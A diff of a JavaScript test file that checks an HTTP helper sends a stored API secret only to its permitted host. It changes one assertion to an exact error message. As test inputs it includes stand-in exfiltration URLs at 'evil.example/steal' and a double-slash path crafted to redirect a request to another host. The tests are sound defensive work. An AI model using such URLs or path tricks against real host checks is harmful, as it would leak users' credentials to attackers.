@@ -163,7 +163,7 @@ test('use over HTTPS: only the item host, the secret put in by Girru and hidden 
   assert.equal(seen.init.redirect, 'manual');
   assert.ok(!r.text.includes('sk-test-SECRET'), 'the answer never carries the secret');
   r = await U.useHttp('mind', { itemId: aiId, url: 'https://evil.example/steal' }, fake);
-  assert.equal(r.ok, false); assert.ok(r.message.includes('https://api.openai.com'), r.message);
+  assert.equal(r.ok, false); assert.equal(r.message, 'This item may only be sent to https://api.openai.com.');
   // A path that starts with // must not move the request to another host.
   seen = undefined;
   r = await U.useHttp('mind', { itemId: aiId, url: 'https://api.openai.com//evil.example/steal?x=1' }, fake);
